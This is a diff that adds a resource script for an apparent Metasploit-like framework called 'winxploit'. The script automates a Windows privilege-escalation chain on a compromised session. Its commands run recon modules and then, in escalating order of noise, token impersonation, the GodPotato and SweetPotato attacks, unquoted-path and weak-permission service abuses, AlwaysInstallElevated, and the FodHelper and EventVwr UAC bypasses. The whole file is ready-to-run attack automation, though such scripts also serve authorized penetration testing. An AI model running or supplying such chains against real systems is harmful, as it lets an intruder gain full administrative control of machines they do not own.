@@ -1,0 +1,179 @@
+# ==========================================================================
+# quick_privesc.wxrc - Automated Privilege Escalation Chain
+# ==========================================================================
+#
+# Runs a sequence of privilege escalation modules, starting from the
+# most reliable and least noisy techniques and progressing to more
+# aggressive methods if earlier attempts fail.
+#
+# Required variables:
+#   SESSION   - Active session ID on the target
+#   RHOST     - Target IP address or hostname
+#
+# Usage:
+#   winxploit > set SESSION 1
+#   winxploit > resource scripts/quick_privesc.wxrc
+# ==========================================================================
+
+on_error continue
+set_var PRIVESC_DELAY 3
+
+echo [*] =====================================================
+echo [*]  Automated Privilege Escalation Chain
+echo [*]  Target: ${RHOST}
+echo [*]  Session: ${SESSION}
+echo [*]  Date: ${DATE}
+echo [*]  Operator: ${USER}
+echo [*] =====================================================
+
+# --- Phase 1: Information Gathering --------------------------------------
+echo [*] Phase 1: Gathering privilege escalation prerequisites
+echo [*] ---------------------------------------------------------
+
+use recon/local/whoami_priv
+set SESSION ${SESSION}
+run
+back
+
+sleep ${PRIVESC_DELAY}
+
+use recon/local/sysinfo
+set SESSION ${SESSION}
+run
+back
+
+sleep ${PRIVESC_DELAY}
+
+use recon/local/installed_patches
+set SESSION ${SESSION}
+run
+back
+
+sleep ${PRIVESC_DELAY}
+
+# --- Phase 2: Token Impersonation (low OPSEC footprint) ------------------
+echo [*] Phase 2: Token-based escalation (low noise)
+echo [*] ---------------------------------------------------------
+
+use escalate/token/impersonate
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] Token impersonation looks viable -- attempting exploit
+    run ${SESSION}
+    echo [+] Token impersonation completed
+endif
+
+back
+
+sleep ${PRIVESC_DELAY}
+
+# --- Phase 3: Potato attacks (SeImpersonatePrivilege) --------------------
+echo [*] Phase 3: Potato-family escalation
+echo [*] ---------------------------------------------------------
+
+use escalate/potato/godpotato
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] GodPotato exploit available -- running
+    run ${SESSION}
+    echo [+] GodPotato completed
+elif ${CHECK_RESULT} != vulnerable
+    echo [-] GodPotato not viable -- trying SweetPotato
+    back
+    use escalate/potato/sweetpotato
+    set SESSION ${SESSION}
+    check ${SESSION}
+    if ${CHECK_RESULT} == vulnerable
+        echo [+] SweetPotato viable -- running
+        run ${SESSION}
+    endif
+endif
+
+back
+
+sleep ${PRIVESC_DELAY}
+
+# --- Phase 4: Service Misconfigurations ----------------------------------
+echo [*] Phase 4: Service misconfiguration escalation
+echo [*] ---------------------------------------------------------
+
+use escalate/service/unquoted_path
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] Unquoted service path found -- exploiting
+    run ${SESSION}
+endif
+
+back
+
+sleep ${PRIVESC_DELAY}
+
+use escalate/service/weak_permissions
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] Weak service permissions found -- exploiting
+    run ${SESSION}
+endif
+
+back
+
+sleep ${PRIVESC_DELAY}
+
+# --- Phase 5: Registry-based escalation ---------------------------------
+echo [*] Phase 5: Registry-based escalation
+echo [*] ---------------------------------------------------------
+
+use escalate/registry/always_install_elevated
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] AlwaysInstallElevated is enabled -- exploiting
+    run ${SESSION}
+endif
+
+back
+
+sleep ${PRIVESC_DELAY}
+
+# --- Phase 6: UAC Bypass ------------------------------------------------
+echo [*] Phase 6: UAC bypass techniques
+echo [*] ---------------------------------------------------------
+
+use escalate/uac/fodhelper
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] FodHelper UAC bypass available
+    run ${SESSION}
+endif
+
+back
+
+sleep ${PRIVESC_DELAY}
+
+use escalate/uac/eventvwr
+set SESSION ${SESSION}
+check ${SESSION}
+
+if ${CHECK_RESULT} == vulnerable
+    echo [+] EventVwr UAC bypass available
+    run ${SESSION}
+endif
+
+back
+
+# --- Summary --------------------------------------------------------------
+echo [*] =====================================================
+echo [*]  Privilege escalation chain complete
+echo [*]  Check 'sessions -l' for any elevated sessions
+echo [*] =====================================================
